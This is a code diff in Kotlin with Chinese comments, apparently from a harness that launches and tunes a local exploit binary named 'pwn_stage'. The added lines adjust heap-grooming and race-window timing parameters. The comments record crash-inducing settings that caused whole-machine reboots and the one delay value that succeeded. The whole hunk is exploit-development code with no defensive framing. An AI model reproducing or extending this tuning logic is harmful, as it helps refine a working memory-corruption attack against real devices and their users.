@@ -1405,12 +1405,17 @@ done
         // 用 behind=2048B（旧 payload 默认值）；8225930 把首轮改成 512B 后，
         // 11:23 全量扫描 2781 次零命中、全绿门限全是 rmem=1344 假阳性。
         // 首轮恢复 2048B 复现实证成功配置，其他尺寸留作 QUARANTINE 重试相位轮换。
+        // 【2026-12-27 自动重启收敛】12/26 11:02(attempt=96) 与 12/27 11:43(attempt=56)
+        // 两次整机自动重启都精确停在 delay=44 lead=0 qlag=0；从 240cf 扫描表剔除 44us 档，
+        // 并把唯一成功档 60us 前置。REBIRTH_DELAYS 由 payload 原生支持（上限 64 项）。
         fun agi240ScanEnv(phase: Int): String {
             val bsz = intArrayOf(2048, 1024, 256, 1536, 64, 512)[phase % 6]
             val p = intArrayOf(2560, 2304, 2816, 2176, 2944)[phase % 5]
             val g = intArrayOf(40, 25, 60, 30, 45)[phase % 5]
+            val delays = "60,64,68,72,76,80,84,88,96,104,112,120,128,136,144,160,176,192,208,40,48,52,56"
             return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 " +
-                "KP_BEHIND_SIZE=$bsz REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g "
+                "KP_BEHIND_SIZE=$bsz REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g " +
+                "REBIRTH_DELAYS=$delays "
         }
         fun startStage(env: String) {
             // 【坑】环境变量必须经 env 传给 setsid 启动的程序。直接写 `setsid REBIRTH_SCAN=1 ./pwn_stage`
